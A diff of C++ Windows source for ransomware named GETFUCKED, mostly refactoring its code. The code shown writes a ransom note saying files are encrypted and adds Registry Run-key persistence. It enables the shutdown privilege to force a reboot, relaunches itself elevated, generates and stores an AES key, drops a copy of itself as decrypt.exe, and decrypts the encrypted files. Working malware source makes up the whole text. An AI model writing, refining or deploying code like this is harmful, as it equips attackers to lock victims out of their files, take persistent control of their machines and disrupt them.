-        SystemParametersInfoW(SPI_SETDESKWALLPAPER, 0, (PVOID)wp.c_str(), SPIF_UPDATEINIFILE | SPIF_SENDCHANGE);
+        SystemParametersInfoW(SPI_SETDESKWALLPAPER, 0, (PVOID)wp.c_str(),
+                              SPIF_UPDATEINIFILE | SPIF_SENDCHANGE);
     }
     DeleteObject(bmp); DeleteDC(mem); ReleaseDC(NULL, dc);
 }
 static void StageTwo() {
     Log("stage two");
 
-    std::string msg =
-        "=====================================\r\n"
-        "           G E T F U C K E D\r\n"
-        "=====================================\r\n\r\n"
-        "All your files are encrypted.\r\n\r\n"
-        "1. Open the Documents folder\r\n"
-        "2. Run decrypt.exe\r\n"
-        "3. No key needed, just click Yes\r\n\r\n"
-        "Your key: " + Hex(g_key, 32) + "\r\n"
-        "Verify : " + g_token + "\r\n\r\n"
-        "Encrypted files: " + std::to_string(g_encCount.load()) + "\r\n"
-        "Accounts made  : " + std::to_string(g_created.load()) + "\r\n\r\n"
-        "Password for every GETFUCKED account: GetFucked\r\n";
+    std::string msg = "";
+    msg += "=====================================\r\n";
+    msg += "           G E T F U C K E D\r\n";
+    msg += "=====================================\r\n\r\n";
+    msg += "All your files are encrypted.\r\n\r\n";
+    msg += "1. Open the Documents folder\r\n";
+    msg += "2. Run decrypt.exe\r\n";
+    msg += "3. No key needed, just click Yes\r\n\r\n";
+    msg += "Your key: " + Hex(g_key, 32) + "\r\n";
+    msg += "Verify : " + g_token + "\r\n\r\n";
+    msg += "Encrypted files: " + std::to_string(g_encCount.load()) + "\r\n";
+    msg += "Accounts made  : " + std::to_string(g_created.load()) + "\r\n\r\n";
+    msg += "Password for every GETFUCKED account: GetFucked\r\n";
+
     std::wstring note = g_docs + L"\\README_GETFUCKED.txt";
     WriteAllA(note, msg);
 
     HKEY h;
-    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, NULL, 0, KEY_WRITE, NULL, &h, NULL) == ERROR_SUCCESS) {
+    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                        0, NULL, 0, KEY_WRITE, NULL, &h, NULL) == ERROR_SUCCESS) {
         std::wstring cmd = L"notepad.exe \"" + note + L"\"";
-        RegSetValueExW(h, L"GETFUCKED", 0, REG_SZ, (const BYTE*)cmd.c_str(), (DWORD)((cmd.size() + 1) * 2));
+        RegSetValueExW(h, L"GETFUCKED", 0, REG_SZ, (const BYTE*)cmd.c_str(),
+                       (DWORD)((cmd.size() + 1) * 2));
         RegCloseKey(h);
     }
     RedTheme();
     Log("reboot");
     Sleep(2500);
-    if (!IsElevated()) {
-        HANDLE t;
-        if (OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &t)) {
-            TOKEN_PRIVILEGES tp{};
-            tp.PrivilegeCount = 1;
-            LookupPrivilegeValueW(NULL, SE_SHUTDOWN_NAME, &tp.Privileges[0].Luid);
-            tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
-            AdjustTokenPrivileges(t, FALSE, &tp, sizeof(tp), NULL, NULL);
-            CloseHandle(t);
-        }
+
+    HANDLE t;
+    if (OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &t)) {
+        TOKEN_PRIVILEGES tp{};
+        tp.PrivilegeCount = 1;
+        LookupPrivilegeValueW(NULL, SE_SHUTDOWN_NAME, &tp.Privileges[0].Luid);
+        tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+        AdjustTokenPrivileges(t, FALSE, &tp, sizeof(tp), NULL, NULL);
+        CloseHandle(t);
     }
     ExitWindowsEx(EWX_REBOOT | EWX_FORCEIFHUNG, 0);
 }
@@ -1159,10 +1177,18 @@ static bool LoadCandidate(const std::wstring& path, BYTE key[32], std::string& t
     size_t tp = s.find("token=");
     size_t rp = s.find("root=");
     if (kp == std::string::npos || tp == std::string::npos) return false;
-    std::string kh = s.substr(kp + 4, s.find('\r', kp) - kp - 4);
-    token = s.substr(tp + 6, s.find('\r', tp) - tp - 6);
-    if (rp != std::string::npos)
-        root = A2W(s.substr(rp + 5, s.find('\r', rp) - rp - 5));
+
+    size_t ke = s.find('\r', kp);
+    if (ke == std::string::npos) ke = s.size();
+    size_t te = s.find('\r', tp);
+    if (te == std::string::npos) te = s.size();
+    std::string kh = s.substr(kp + 4, ke - kp - 4);
+    token = s.substr(tp + 6, te - tp - 6);
+    if (rp != std::string::npos) {
+        size_t re = s.find('\r', rp);
+        if (re == std::string::npos) re = s.size();
+        root = A2W(s.substr(rp + 5, re - rp - 5));
+    }
     std::vector<BYTE> kb;
     if (!FromHex(kh, kb) || kb.size() != 32) return false;
     memcpy(key, kb.data(), 32);
@@ -1171,12 +1197,16 @@ static bool LoadCandidate(const std::wstring& path, BYTE key[32], std::string& t
 }
 static bool LoadKey(BYTE key[32], std::wstring& root) {
     std::string tok;
-    std::vector<std::wstring> cands = {
-        ExeDir() + L"\\state.txt", StateFile(), KeyFile(),
-        Known(CSIDL_PROFILE) + L"\\state.txt"
-    };
-    for (auto& c : cands) {
-        if (LoadCandidate(c, key, tok, root)) { Log("key ok from %s", W2A(c).c_str()); return true; }
+    std::vector<std::wstring> cands;
+    cands.push_back(ExeDir() + L"\\state.txt");
+    cands.push_back(StateFile());
+    cands.push_back(KeyFile());
+    cands.push_back(Known(CSIDL_PROFILE) + L"\\state.txt");
+    for (size_t i = 0; i < cands.size(); i++) {
+        if (LoadCandidate(cands[i], key, tok, root)) {
+            Log("key ok from %s", W2A(cands[i]).c_str());
+            return true;
+        }
     }
     HKEY h;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\GETFUCKED", 0, KEY_READ, &h) == ERROR_SUCCESS) {
@@ -1195,8 +1225,9 @@ static bool LoadKey(BYTE key[32], std::wstring& root) {
     return false;
 }
 static int DecryptAll(const std::wstring& base) {
-    int ok = 0, bad = 0;
-    std::vector<std::wstring> stack{ base };
+    int ok = 0;
+    std::vector<std::wstring> stack;
+    stack.push_back(base);
     while (!stack.empty()) {
         std::wstring cur = stack.back();
         stack.pop_back();
@@ -1215,12 +1246,12 @@ static int DecryptAll(const std::wstring& base) {
             if (nm.size() <= l || _wcsicmp(nm.c_str() + nm.size() - l, L".GETFUCKED") != 0) continue;
 
             std::vector<BYTE> raw;
-            if (!ReadAllW(full, raw) || raw.size() < 21) { bad++; continue; }
-            if (memcmp(raw.data(), "GFK1", 4) != 0) { bad++; continue; }
+            if (!ReadAllW(full, raw) || raw.size() < 21) continue;
+            if (memcmp(raw.data(), "GFK1", 4) != 0) continue;
             std::vector<BYTE> pt;
-            if (!AesCbc(false, raw.data() + 4, raw.data() + 20, raw.size() - 20, pt)) { bad++; continue; }
+            if (!AesCbc(false, raw.data() + 4, raw.data() + 20, raw.size() - 20, pt)) continue;
             std::wstring dst = full.substr(0, full.size() - l);
-            if (!WriteAllW(dst, pt.data(), pt.size())) { bad++; continue; }
+            if (!WriteAllW(dst, pt.data(), pt.size())) continue;
             DeleteFileW(full.c_str());
             ok++;
         } while (FindNextFileW(h, &fd));
@@ -1231,17 +1262,16 @@ static int DecryptAll(const std::wstring& base) {
 static void DoDecrypt() {
     BYTE key[32]{};
     std::wstring root;
-    bool have = LoadKey(key, root);
-    if (!have) {
-        MessageBoxW(NULL, L"No key found. Put state.txt next to decrypt.exe.", L"GETFUCKED", MB_ICONERROR);
+    if (!LoadKey(key, root)) {
+        MessageBoxW(NULL, L"No key found. Put state.txt next to decrypt.exe.",
+                    L"GETFUCKED", MB_ICONERROR);
         return;
     }
     memcpy(g_key, key, 32);
     if (root.empty()) root = Known(CSIDL_PROFILE);
 
-    int r = MessageBoxW(NULL,
-        L"Decrypt all your files now?\r\n\r\nClick Yes to start.",
-        L"GETFUCKED", MB_YESNO | MB_ICONQUESTION);
+    int r = MessageBoxW(NULL, L"Decrypt all your files now?\r\n\r\nClick Yes to start.",
+                        L"GETFUCKED", MB_YESNO | MB_ICONQUESTION);
     if (r != IDYES) return;
 
     int n = DecryptAll(root);
@@ -1249,7 +1279,9 @@ static void DoDecrypt() {
 
     if (n > 0) {
         HKEY h;
-        if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_DELETE, &h) == ERROR_SUCCESS) {
+        if (RegOpenKeyExW(HKEY_CURRENT_USER,
+                          L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                          0, KEY_SET_VALUE, &h) == ERROR_SUCCESS) {
             RegDeleteValueW(h, L"GETFUCKED");
             RegCloseKey(h);
         }
@@ -1275,14 +1307,12 @@ static void UserThread() {
 }
 static void StageOne() {
     g_docs = Known(CSIDL_PERSONAL);
-    g_self = L"";
+
     wchar_t self[MAX_PATH] = { 0 };
     GetModuleFileNameW(NULL, self, MAX_PATH);
-    g_self = self;
 
     if (!IsElevated()) { RelaunchElevated(); return; }
 
-    // staging
     g_root = TempDir() + L"gf_" + std::to_wstring(GetTickCount64());
     MkDir(g_root);
 
@@ -1290,15 +1320,15 @@ static void StageOne() {
     GenKey();
     SaveKey();
 
-    // decryptor droppen
     std::wstring dec = g_docs + L"\\decrypt.exe";
-    if (CopyFileW(g_self.c_str(), dec.c_str(), FALSE)) Log("decrypt.exe in Documents: OK");
+    if (CopyFileW(self, dec.c_str(), FALSE)) Log("decrypt.exe in Documents: OK");
     else Log("decrypt.exe copy FAIL %lu", GetLastError());
 
-    // opstart
     HKEY h;
-    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, NULL, 0, KEY_WRITE, NULL, &h, NULL) == ERROR_SUCCESS) {
-        RegSetValueExW(h, L"GETFUCKED", 0, REG_SZ, (const BYTE*)dec.c_str(), (DWORD)((dec.size() + 1) * 2));
+    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                        0, NULL, 0, KEY_WRITE, NULL, &h, NULL) == ERROR_SUCCESS) {
+        RegSetValueExW(h, L"GETFUCKED", 0, REG_SZ, (const BYTE*)dec.c_str(),
+                       (DWORD)((dec.size() + 1) * 2));
         RegCloseKey(h);
     }
 
